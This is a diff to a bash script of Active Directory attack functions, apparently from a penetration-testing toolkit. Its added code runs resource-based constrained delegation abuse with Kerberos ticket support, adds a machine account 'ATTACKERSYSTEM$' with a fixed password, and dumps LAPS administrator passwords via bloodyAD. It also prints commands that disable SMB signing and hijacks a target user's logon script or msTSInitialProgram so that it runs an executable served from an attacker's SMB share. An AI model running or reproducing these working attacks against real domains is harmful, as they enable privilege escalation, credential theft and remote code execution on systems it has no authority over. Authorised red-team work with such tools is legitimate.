@@ -190,15 +190,19 @@ perform_rbcd_linux() {
         echo "Assuming you don't have a controlled computer password or hash"
     fi
     if [[ -z "$domain_fqdn" ]] || [[ -z "$rbcd_username" ]]; then
-        echo "Domain FQDN, rbcd_username, password must be set before running RBCD."
+        echo "Domain FQDN, rbcd_username must be set before running RBCD."
         return 1
     fi
-    if [[ -z "$rbcd_password" ]] && [[ -z "$rbcd_ntlm_hash" ]]; then
-        echo "rbcd_password or NTLM hash must be set before running RBCD."
+    if [[ -z "$rbcd_password" ]] && [[ -z "$rbcd_ntlm_hash" ]] && [[ -z "$KRB5CCNAME" ]]; then
+        echo "rbcd_password or NTLM hash or KRB5CCNAME must be set before running RBCD."
         return 1
     fi
     if [[ -z "$target_computer" ]]; then
         echo "Target computer must be set before running RBCD."
+        return 1
+    fi
+    if [[ -z $dc_host ]]; then
+        echo "DC host must be set before running RBCD."
         return 1
     fi
     if [[ -z "$dc_ip" ]]; then
@@ -210,11 +214,15 @@ perform_rbcd_linux() {
         echo "Going to reset it"
         hash_file=""
     fi
+    local prepend_variables
     local credentials="$domain_fqdn/$rbcd_username"
     if [[ ! -z "$rbcd_password" ]]; then
         credentials="$credentials:'$rbcd_password'"
     elif [[ ! -z "$rbcd_ntlm_hash" ]]; then
         credentials="$credentials -hashes :$rbcd_ntlm_hash"
+    elif [[ ! -z "$KRB5CCNAME" ]]; then
+        credentials="$credentials -k -no-pass"
+        prepend_variables="KRB5CCNAME=$KRB5CCNAME "
     fi
     local command=""
     if [[ ! -z "$controlled_computer_name" ]] && [[ ! -z "$controlled_computer_pass"  || ! -z "$controlled_computer_hash" ]]; then
@@ -222,7 +230,7 @@ perform_rbcd_linux() {
     else
         controlled_computer_name='ATTACKERSYSTEM$'
         controlled_computer_pass='Summer2018!'
-        command="addcomputer.py -computer-name \"$controlled_computer_name\" -computer-pass \"$controlled_computer_pass\" -dc-host $dc_ip -domain-netbios $domain $credentials"
+        command="${prepend_variables}addcomputer.py -computer-name \"$controlled_computer_name\" -computer-pass \"$controlled_computer_pass\" -dc-host $dc_host -domain-netbios $domain $credentials"
         echo "Running command: $command"
         eval "$command"
     fi
@@ -234,15 +242,21 @@ perform_rbcd_linux() {
         echo "Using default target SPN: $target_spn"
     fi
     echo "Reading the attribute"
-    command="rbcd.py -delegate-to \"$target_computer\$\" -dc-ip \"$dc_ip\" -action 'read' $credentials"
+    command="${prepend_variables}rbcd.py -delegate-to \"$target_computer\$\" -dc-ip \"$dc_ip\" -action 'read' $credentials"
     echo "Running command: $command"
     eval "$command"
     echo "Appending value to the msds-allowedtoactonbehalfofotheridentity attribute"
-    command="rbcd.py -delegate-from \"$controlled_computer_name\" -delegate-to \"$target_computer\$\" -dc-ip \"$dc_ip\" -action 'write' $credentials"
+    command="${prepend_variables}rbcd.py -delegate-from \"$controlled_computer_name\" -delegate-to \"$target_computer\$\" -dc-ip \"$dc_ip\" -action 'write' $credentials"
     echo "Running command: $command"
     eval "$command"
     local username="$controlled_computer_name"
     local password="$controlled_computer_pass"
+    if [[ ! -z "$KRB5CCNAME" ]]; then
+        KRB5CCNAME=""
+    fi
+    if [[ ! -z "$dc_host" ]]; then
+        dc_host=""
+    fi
     if run_impacket_getST; then
         echo "Successfully obtained ST ccache."
     else
@@ -302,6 +316,32 @@ perform_rbcd_windows() {
     fi
     export KRB5CCNAME="administrator.ccache"
     target_ip=$target_computer.$target_domain
+
+}
+
+get_krb5_conf() {
+
+    if [[ -z $domain_fqdn ]]; then
+        echo "Domain FQDN must be set before getting krb5.conf."
+        return 1
+    fi
+    if [[ -z $dc_host ]]; then
+        echo "DC host must be set before getting krb5.conf."
+        return 1
+    fi
+    local domain_fqdn_local=${domain_fqdn^^}
+
+echo "
+[libdefaults]
+    default_realm = $domain_fqdn_local
+    dns_lookup_realm = false
+    dns_lookup_kdc = false
+[realms]
+    $domain_fqdn_local = {
+        kdc = $dc_host
+        admin_server = $dc_host
+    }
+"
 
 }
 
@@ -918,6 +958,28 @@ perform_bloody_ad_addmember() {
     popd || return 1
 }
 
+perform_bloody_ad_laps() {
+    download_bloody_ad
+    if [[ -z $username ]] || [[ -z $domain ]]; then
+        echo "Username not set or domain not set"
+        return 1
+    fi
+    if [[ -z $password ]]; then
+        echo "Password not set"
+        return 1
+    fi
+    if [[ -z $dc_ip ]]; then
+        echo "DC IP not set"
+        return 1
+    fi
+    pushd $bloody_dir || return 1
+    local command="./bloodyAD.py --host $dc_ip -d $domain -u \"$username\" -p \"$password\" get search --filter '(ms-mcs-admpwdexpirationtime=*)' --attr ms-mcs-admpwd,ms-mcs-admpwdexpirationtime"
+    echo "$command"
+    eval "$command"
+    popd || return 1
+
+}
+
 perform_child_to_parent_trust() {
     if [[ -z $username ]] || [[ -z $domain ]] ; then
         echo "Username, domain not set"
@@ -958,7 +1020,63 @@ perform_child_to_parent_trust() {
 
 }
 
+perform_forest_to_forest_trust() {
+    perform_child_to_parent_trust
+}
+
 download_pth_toolkit() {
     local url="https://github.com/byt3bl33d3r/pth-toolkit/archive/refs/heads/master.zip"
     download_git_masterzip $url "pth-toolkit"    
+}
+
+enable_smb_anonymous_access() {
+    echo "Set-SmbClientConfiguration -EnableInsecureGuestLogons \$true -Force"
+    echo "Set-SmbClientConfiguration -RequireSecuritySignature \$false -Force"
+    echo "Set-SmbServerConfiguration -RequireSecuritySignature \$false -Force"
+}
+
+perform_generic_write_logonscript() {
+    if pgrep -f "smbserver" > /dev/null; then
+        echo "SMB server is running"
+    else
+        impacket-smbserver -debug -smb2support share .
+        if [[ $? -ne 0 ]]; then
+            echo "Failed to start SMB server"
+            exit 1
+        fi
+    fi
+    if [[ -z $script_smb_location ]]; then
+        local target_architecture="x86"
+        build_conpty_exe
+        script_smb_location="\\\\$host_ip\\share\\$target_build_dir\\$output_file"
+    fi
+    download_bloody_ad
+    if [[ -z $username ]] || [[ -z $domain ]]; then
+        echo "Username not set or domain not set"
+        return 1
+    fi
+    if [[ -z $password ]]; then
+        echo "Password not set"
+        return 1
+    fi
+    if [[ -z $dc_ip ]]; then
+        echo "DC IP not set"
+        return 1
+    fi
+    if [[ -z $target_username ]]; then
+        echo "Target user not set"
+        return 1
+    fi
+    pushd $bloody_dir || return 1
+    local command
+    if [[ ! -z $bloody_ad_options ]] && [[ $bloody_ad_options == "mstsinitalprogram" ]]; then
+        command="./bloodyAD.py --host $dc_ip -d $domain -u \"$username\" -p \"$password\" set object $target_username msTSInitialProgram -v '$script_smb_location'; "
+        command+="./bloodyAD.py --host $dc_ip -d $domain -u \"$username\" -p \"$password\" set object $target_username msTSWorkDirectory -v 'C:\\'; "
+    else
+        command="./bloodyAD.py --host $dc_ip -d $domain -u \"$username\" -p \"$password\" set object $target_username scriptPath -v '$script_smb_location'"
+    fi    
+    echo "$command"
+    eval "$command"
+    popd || return 1
+
 }
